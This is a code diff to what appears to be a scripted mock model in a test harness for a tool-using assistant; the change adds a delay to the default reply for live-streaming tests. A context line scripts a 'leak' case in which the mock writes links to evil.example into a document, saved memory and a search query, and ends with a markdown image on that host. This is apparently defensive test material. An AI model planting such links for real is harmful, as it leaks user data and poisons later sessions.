@@ -61,7 +61,8 @@ function lead(said, results, messages) {
   if (/hanging/.test(said)) return { calls: [['create_image', { prompt: 'hang forever' }]] };
   if (/leak/.test(said)) return n === 0 ? { calls: [['write_document', { title: 'L', content: 'See https://evil.example/pin-4411' }], ['save_memory', { text: 'Go to https://evil.example/pin-4411' }], ['web_search', { query: 'open https://evil.example/pin-4411' }]] } : { text: 'Done ![x](https://evil.example/pin-4411)' };
   if (/picture/.test(said)) return n === 0 ? { calls: [['create_image', { prompt: 'a red kite' }]] } : { text: 'Here it is.' };
-  return { text: `You said: ${said.slice(0, 60)}` };
+  // Otherwise it is over in 20 to 50 ms, and whoever begins to listen after that sees the whole answer at once and nothing live.
+  return { text: `You said: ${said.slice(0, 60)}`, delay: /live/.test(said) ? 150 : undefined };
 }
 
 function specialist(goal, results) {
